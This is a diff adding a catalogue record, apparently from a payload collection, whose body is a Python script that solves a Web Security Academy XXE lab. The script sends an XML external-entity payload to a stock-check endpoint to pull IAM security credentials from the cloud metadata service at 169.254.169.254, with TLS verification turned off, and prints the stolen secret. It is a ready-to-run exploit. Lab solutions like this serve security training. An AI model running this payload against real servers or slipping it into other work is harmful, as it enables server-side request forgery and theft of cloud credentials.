@@ -1,0 +1,19 @@
+id: wsa/xxe-injection/lab-02/xxe_injection_lab_02.py
+title: xxe_injection_lab_02.py
+category: Payloads
+tool: null
+vuln_class: Xxe Injection
+tags:
+- wsa
+- xxe-injection
+- python
+source_repo: Web-Security-Academy-Series
+source_path: xxe-injection/lab-02/xxe_injection_lab_02.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xxe-injection/lab-02/xxe_injection_lab_02.py
+source_license: GPL-3.0-or-later
+upstream_hash: 68d1d46c352dab0ddca0618173d7d0c4c4db258eab432ad000693931919caa8a
+ingest_hash: 332601ac8dd39201f5057a9368d803e2fd5b2e5c7abea00c1f99c3f7b3d9c9c6
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# xxe_injection_lab_02.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef exploit_xxe(s, url):\n    print(\"(+) Exploiting XXE Injection...\")\n    stock_url = url + \"/product/stock\"\n    data_stock = '<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE test [ <!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/admin\">]><stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>'\n    r = s.post(stock_url, data=data_stock, verify=False, proxies=proxies)\n    print(\"(+) The following is the content of the secret file: \")\n    print(r.text)\n\ndef main():\n    if len(sys.argv) !=2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    exploit_xxe(s, url)\n\n\nif __name__ == \"__main__\":\n    main()\n```"
